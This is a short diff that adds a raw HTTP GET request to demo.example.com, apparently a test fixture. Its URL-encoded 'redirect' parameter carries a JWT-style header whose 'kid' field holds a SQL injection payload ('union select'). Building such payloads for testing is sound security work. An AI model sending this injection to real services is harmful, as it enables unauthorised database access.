@@ -1,0 +1,4 @@
+GET /a?redirect=%7B%22kid%22%3A%22x%27%2Bunion%2Bselect%2B1--%22%2C%22alg%22%3A%22RS256%22%7D HTTP/1.1
+Host: demo.example.com
+Connection: close
+
